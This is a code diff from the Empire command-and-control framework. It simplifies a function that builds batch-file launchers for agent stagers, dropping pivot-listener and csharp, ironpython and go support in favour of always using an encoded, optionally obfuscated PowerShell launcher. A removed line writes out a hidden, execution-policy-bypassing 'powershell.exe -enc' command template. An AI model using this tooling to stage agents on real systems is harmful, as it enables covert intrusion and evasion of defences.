@@ -5,8 +5,6 @@ from empire.server.core.exceptions import (
 )
 from empire.server.core.module_context import ModuleContext
 from empire.server.core.module_models import ModuleResult
-from empire.server.core.transport import Carrier
-from empire.server.listeners.pivot.base import PIVOT_LISTENER_MODULES
 
 MAX_BAT_LAUNCHER_CHARS = 8192
 
@@ -15,7 +13,6 @@ def _bat_launcher(  # noqa: PLR0913
     main_menu,
     listener_name,
     *,
-    language="powershell",
     delete=True,
     obfuscate=False,
     obfuscation_command=r"Token\All\1",
@@ -25,59 +22,18 @@ def _bat_launcher(  # noqa: PLR0913
     with SessionLocal() as db:
         listener = main_menu.listenersv2.get_by_name(db, listener_name)
         host = listener.options["Host"]["Value"]
-        listener_module = listener.module
 
     if not host:
         raise StagerGenerationException("Error in launcher command generation.")
 
-    stagergen = main_menu.stagergenv2
-    launcher = ""
-    # A pivot child gets the same one-liners; they stage it through the parent.
-    if listener_module == "http" or listener_module in PIVOT_LISTENER_MODULES:
-        if language == "powershell":
-            launcher = stagergen.generate_launcher(
-                listener_name=listener_name,
-                language="powershell",
-                encode=True,
-                obfuscate=obfuscate,
-                obfuscation_command=obfuscation_command,
-                bypasses=bypasses,
-            )
-        elif language in ["csharp", "ironpython"]:
-            oneliner = stagergen.generate_launcher(
-                listener_name,
-                language=language,
-                carrier=Carrier.POWERSHELL_ENC,
-                obfuscate=obfuscate,
-                obfuscation_command=obfuscation_command,
-                bypasses=bypasses,
-            )
-            launcher = (
-                f"powershell.exe -nop -ep bypass -w 1 -enc {oneliner.split('-enc ')[1]}"
-            )
-        elif language == "go":
-            launcher = stagergen.generate_go_exe_oneliner(
-                language=language,
-                obfuscate=obfuscate,
-                obfuscation_command=obfuscation_command,
-                encode=True,
-                listener_name=listener_name,
-                bypasses=bypasses,
-            )
-    elif language == "powershell":
-        launcher = stagergen.generate_launcher(
-            listener_name=listener_name,
-            language="powershell",
-            encode=True,
-            obfuscate=obfuscate,
-            obfuscation_command=obfuscation_command,
-            bypasses=bypasses,
-        )
-    else:
-        raise StagerGenerationException(
-            f"launcher_bat does not support Language={language} with a "
-            f"{listener_module} listener."
-        )
+    launcher = main_menu.stagergenv2.generate_launcher(
+        listener_name=listener_name,
+        language="powershell",
+        encode=True,
+        obfuscate=obfuscate,
+        obfuscation_command=obfuscation_command,
+        bypasses=bypasses,
+    )
 
     if len(launcher) > MAX_BAT_LAUNCHER_CHARS:
         raise StagerGenerationException(
